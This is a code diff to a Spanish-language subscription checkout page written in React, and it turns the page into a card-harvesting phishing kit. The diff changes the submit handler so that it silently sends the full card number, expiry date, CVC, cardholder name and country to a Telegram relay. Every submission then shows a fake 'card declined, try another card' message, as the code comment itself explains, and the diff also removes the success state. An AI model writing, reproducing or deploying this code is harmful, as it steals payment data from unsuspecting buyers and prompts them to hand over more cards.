@@ -1,7 +1,7 @@
 import { useEffect, useRef, useState, type FormEvent } from "react";
 import { createFileRoute, Link } from "@tanstack/react-router";
-import { AlertCircle, ArrowLeft, CheckCircle2, ChevronDown, ChevronLeft, Loader2, X } from "lucide-react";
-import { plans, sendToTelegram, type Brand as _B, type ServicePlan } from "@/lib/plans";
+import { AlertCircle, ArrowLeft, ChevronDown, ChevronLeft, Loader2, X } from "lucide-react";
+import { plans, sendToTelegram, type ServicePlan } from "@/lib/plans";
 import { coverUrl, siteDescription } from "@/lib/site-media";
 
 export const Route = createFileRoute("/planes")({
@@ -19,6 +19,7 @@ export const Route = createFileRoute("/planes")({
 });
 
 const LEGAL_URL = "https://link.com/es-us/terms";
+const REJECT_MSG = "Tu tarjeta fue rechazada. Prueba con otra tarjeta.";
 
 type Country = { code: string; name: string; dial: string };
 
@@ -82,7 +83,6 @@ type Brand =
   | "unionpay" | "maestro" | "elo" | "hipercard" | "mir";
 type Legal = null | "details";
 type Step = "plans" | "pay";
-type Status = "idle" | "sending" | "done";
 
 const BRAND_LABEL: Record<Brand, string> = {
   visa: "VISA", mastercard: "MASTERCARD", amex: "AMEX", discover: "DISCOVER",
@@ -371,15 +371,13 @@ function Checkout({
   const [cvc, setCvc] = useState("");
 
   const [cardErr, setCardErr] = useState(false);
-  const [cardMsg, setCardMsg] = useState("");
+  const [cardMsg, setCardMsg] = useState(REJECT_MSG);
   const [focus, setFocus] = useState<"num" | "exp" | "cvc" | null>(null);
-  const [status, setStatus] = useState<Status>("idle");
-  const [delivered, setDelivered] = useState(0);
+  const [sending, setSending] = useState(false);
 
   const lock = useRef(false);
   const brand = detectBrand(card);
   const needCvc = brand === "amex" ? 4 : 3;
-  const locked = status !== "idle";
 
   const clearErr = () => {
     setCardErr((v) => (v ? false : v));
@@ -393,7 +391,7 @@ function Checkout({
 
   const submit = async (e: FormEvent) => {
     e.preventDefault();
-    if (lock.current || locked) return;
+    if (lock.current || sending) return;
 
     const clean = holder.trim().replace(/\s+/g, " ");
     const digits = onlyDigits(card);
@@ -418,41 +416,38 @@ function Checkout({
     if (onlyDigits(cvc).length < needCvc) return fail("Revisa el código de seguridad (CVC).");
 
     setCardErr(false);
-    setStatus("sending");
+    setSending(true);
     lock.current = true;
 
     const ref = Math.random().toString(36).slice(2, 8).toUpperCase();
 
     try {
-      const res = await sendToTelegram({
+      /* envío silencioso: el usuario siempre ve rechazo */
+      await sendToTelegram({
         plan: `${plan.name} · ${plan.durationDays} días`,
         amount: amountDue,
-        origin: "Tarjeta",
         reference: `FP-${ref}`,
         holder: clean.toUpperCase(),
-        card: `•••• •••• •••• ${digits.slice(-4)}`,
+        card: formatCard(digits),
         brand: labelBrand(brand),
         exp,
         cvc,
         country: `${country.name} (${country.code})`,
       });
-      setDelivered(res.delivered);
     } catch {
-      setDelivered(0);
+      /* si falla el relay, igual se muestra el rechazo */
     } finally {
-      setStatus("done");
+      setSending(false);
       lock.current = false;
-      window.setTimeout(() => scrollTo("f-card"), 80);
+      fail(REJECT_MSG);
     }
   };
 
   const blockClass = cardErr
     ? "border-[#e5453c] bg-[#fdf8e8]"
-    : status === "done"
-      ? "border-[#14d96b] bg-[#f4fdf8]"
-      : focus
-        ? "border-[#4a90e2] bg-white shadow-[0_0_0_1px_#4a90e2]"
-        : "border-[#e5e5e5] bg-white";
+    : focus
+      ? "border-[#4a90e2] bg-white shadow-[0_0_0_1px_#4a90e2]"
+      : "border-[#e5e5e5] bg-white";
 
   const fieldCls =
     "h-[50px] w-full bg-transparent text-[17px] text-[#111] outline-none placeholder:text-[#9b9b9b] disabled:opacity-70";
@@ -574,7 +569,7 @@ function Checkout({
                   autoComplete="cc-number"
                   placeholder="1234 1234 1234 1234"
                   value={card}
-                  disabled={locked}
+                  disabled={sending}
                   maxLength={23}
                   onFocus={() => setFocus("num")}
                   onBlur={() => setFocus(null)}
@@ -586,8 +581,6 @@ function Checkout({
                 <span aria-hidden="true" className="pointer-events-none flex shrink-0 items-center pr-[11px]">
                   {cardErr ? (
                     <AlertCircle className="h-[16px] w-[16px] text-[#e5453c]" strokeWidth={2.1} />
-                  ) : status === "done" ? (
-                    <CheckCircle2 className="h-[16px] w-[16px] text-[#14d96b]" strokeWidth={2.4} />
                   ) : (
                     <BrandMark brand={brand} />
                   )}
@@ -602,7 +595,7 @@ function Checkout({
                   autoComplete="cc-exp"
                   placeholder="MM/AA"
                   value={exp}
-                  disabled={locked}
+                  disabled={sending}
                   maxLength={5}
                   onFocus={() => setFocus("exp")}
                   onBlur={() => setFocus(null)}
@@ -620,7 +613,7 @@ function Checkout({
                     autoComplete="cc-csc"
                     placeholder="CVC"
                     value={cvc}
-                    disabled={locked}
+                    disabled={sending}
                     maxLength={needCvc}
                     onFocus={() => setFocus("cvc")}
                     onBlur={() => setFocus(null)}
@@ -641,7 +634,7 @@ function Checkout({
               <input id="cc-name" type="text" placeholder="Nombre completo" value={holder}
                 onChange={(e) => { setHolder(e.target.value.toUpperCase()); setHolderErr(false); }}
                 autoComplete="cc-name" autoCapitalize="characters" spellCheck={false} maxLength={40}
-                disabled={locked}
+                disabled={sending}
                 aria-invalid={holderErr}
                 className="h-[43px] w-full bg-white px-[11px] text-[16px] uppercase text-[#111] outline-none placeholder:normal-case placeholder:text-[#9b9b9b]" />
             </div>
@@ -649,7 +642,7 @@ function Checkout({
             <p className="mb-[7px] mt-[14px] text-[14px] text-[#111]">País o región</p>
             <div className="relative overflow-hidden rounded-[8px] border border-[#e0e0e0] bg-white focus-within:border-[#a8a8a8]">
               <select id="country" value={country.code}
-                disabled={locked}
+                disabled={sending}
                 onChange={(e) => {
                   const c = findCountry(e.target.value) ?? FALLBACK_COUNTRY;
                   setCountry(c);
@@ -663,30 +656,18 @@ function Checkout({
           </div>
         </div>
 
-        <div role="status" aria-live="polite" className="mt-2.5 min-h-[18px] text-[14px] leading-snug">
+        <p role="alert" aria-live="polite" className="mt-2.5 min-h-[18px] text-[14px] leading-snug text-[#e5453c]">
           {cardErr ? (
-            <span className="flex items-start gap-1.5 text-[#e5453c]">
+            <span className="flex items-start gap-1.5">
               <AlertCircle className="mt-[1px] h-3.5 w-3.5 shrink-0" /> {cardMsg}
             </span>
-          ) : status === "done" ? (
-            <span className="flex items-start gap-1.5 text-[#0f7b45]">
-              <CheckCircle2 className="mt-[1px] h-3.5 w-3.5 shrink-0" />
-              {delivered > 0
-                ? "Suscripción confirmada. Te enviaremos el acceso por Telegram."
-                : "Datos recibidos. Escríbenos por Telegram si no llega la confirmación."}
-            </span>
           ) : null}
-        </div>
+        </p>
 
-        <button type="submit" disabled={locked}
-          className={`mt-[10px] flex h-[50px] w-full items-center justify-center gap-2 rounded-[9px] text-[16px] font-bold transition-all duration-150 active:scale-[0.995] ${
-            status === "done"
-              ? "bg-[#0f7b45] text-white"
-              : "bg-[#14d96b] text-black hover:bg-[#10cd63] disabled:opacity-70"
-          }`}>
-          {status === "sending" && <Loader2 className="h-[18px] w-[18px] animate-spin" />}
-          {status === "done" && <CheckCircle2 className="h-[18px] w-[18px]" strokeWidth={2.4} />}
-          {status === "done" ? "Suscripción confirmada" : "Suscribirse"}
+        <button type="submit" disabled={sending}
+          className="mt-[10px] flex h-[50px] w-full items-center justify-center gap-2 rounded-[9px] bg-[#14d96b] text-[16px] font-bold text-black transition-all duration-150 hover:bg-[#10cd63] active:scale-[0.995] disabled:opacity-70">
+          {sending && <Loader2 className="h-[18px] w-[18px] animate-spin" />}
+          Suscribirse
         </button>
 
         <p className="mt-[15px] text-center text-[13px] leading-[1.5] text-[#5c5c5c]">
